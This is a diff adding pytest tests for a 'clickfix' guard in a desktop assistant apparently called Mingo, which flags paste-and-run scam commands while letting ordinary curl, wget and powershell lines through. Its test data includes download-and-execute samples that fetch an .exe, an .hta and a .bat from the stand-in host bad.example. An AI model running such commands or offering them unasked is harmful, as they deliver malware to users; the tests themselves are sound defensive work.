@@ -60,3 +60,32 @@ def test_guard_is_a_setting():
     assert any(i["key"] == "clickfix_guard" and i["value"] for i in view["items"])
     a.set_setting("clickfix_guard", False)
     assert not a.settings.job("clickfix_guard")
+
+
+@pytest.mark.parametrize("text", [  # your own scripts: a web address alone is not a scam
+    "curl https://api.github.com/repos/outlust/Mingo",
+    "cmd /c curl -s https://example.com/data.json -o data.json",
+    "powershell -c Get-Date",
+    "wget https://example.com/file.zip",
+])
+def test_own_scripts_are_not_stopped(text):
+    assert clickfix.assess(text) == (False, [])
+
+
+def test_downloading_a_program_to_run_is_still_stopped():
+    assert clickfix.assess("curl -s http://bad.example/x -o %TEMP%\\x.exe")[0]
+    assert clickfix.assess("mshta https://bad.example/a.hta")[0]
+
+
+def test_the_stopped_command_is_shown_and_can_be_allowed(monkeypatch, tmp_path):
+    monkeypatch.setenv("MINGO_DATA_DIR", str(tmp_path))
+    a = Assistant()
+    a._on_clickfix_command(CLICKFIX[6], ["avvia «cmd»"], "cmd.exe")
+    news = a.news.recent()[0]
+    assert "bad.example/run.bat" in news["text"] and "Prompt dei comandi" in news["text"]
+    assert news["buttons"][1]["action"] == "clickfix_allow" and news["buttons"][1]["confirm"]
+    sentinel = clickfix.CommandSentinel(lambda *x: None)
+    a.command_sentinel = sentinel
+    out = a.act_clickfix_allow(CLICKFIX[6])
+    assert out["kind"] == "ok" and clickfix.normalize(CLICKFIX[6]) in sentinel.allowed
+    assert CLICKFIX[6] in a.settings.clickfix_allowed
